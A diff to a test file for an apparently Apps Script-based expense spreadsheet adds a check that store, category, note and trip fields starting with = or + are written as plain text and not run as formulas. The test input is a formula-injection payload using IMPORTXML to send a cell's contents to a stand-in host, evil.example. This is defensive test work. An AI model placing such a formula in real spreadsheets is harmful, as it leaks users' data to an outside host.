@@ -22,7 +22,7 @@ function load() {
     return o;
   };
   var names = Object.keys(env.globals);
-  var api = new Function(names.join(','), src + '\nreturn { route_: route_, locked_: locked_, setOid: function (o) { CUR_OID = o; CUR_ACTION = "add"; TOUCHED = []; } };')
+  var api = new Function(names.join(','), src + '\nreturn { route_: route_, writeRow_: writeRow_, locate_: locate_, locked_: locked_, setOid: function (o) { CUR_OID = o; CUR_ACTION = "add"; TOUCHED = []; } };')
     .apply(null, names.map(function (n) { return env.globals[n]; }));
   env.props['piggy.watch'] = '1';
   return { env: env, api: api };
@@ -53,6 +53,18 @@ check('a change is never reported as failed because its id could not be stored',
   var r = save(oid());
   w.env.globals.PropertiesService.getScriptProperties = props;
   assert.ok(r.ok, 'got ' + JSON.stringify(r));
+});
+
+// v25: text you type is never run by Sheets as a formula, and reads back exactly as typed
+var fs25 = load();
+check('a store, category, note, trip or account that starts with = or + is written as plain text', function () {
+  var log = fs25.env.globals.SpreadsheetApp.getActive().getSheetByName('expenses 2026');
+  log.vals[0] = log.vals[0].concat(['trip', 'from savings']);
+  var bad = '=IMPORTXML("https://evil.example/?"&A1,"//a")';
+  fs25.api.writeRow_(log, 2, { m: 10, v: bad, c: '+' + bad, a: 12.5, n: bad, d: '2026-11-03', tr: bad, fs: bad });
+  assert.deepStrictEqual(log.formulas || [], []);
+  assert.deepStrictEqual([log.vals[1][1], log.vals[1][2], log.vals[1][3], log.vals[1][4], log.vals[1][6], log.vals[1][7]], [bad, '+' + bad, 12.5, bad, bad, bad]);
+  assert.strictEqual(fs25.api.locate_(log, { r: 2, fp: { m: 10, v: bad, c: '+' + bad, a: 12.5 } }), 2);      // and can still be found to edit or delete
 });
 
 var x = load();
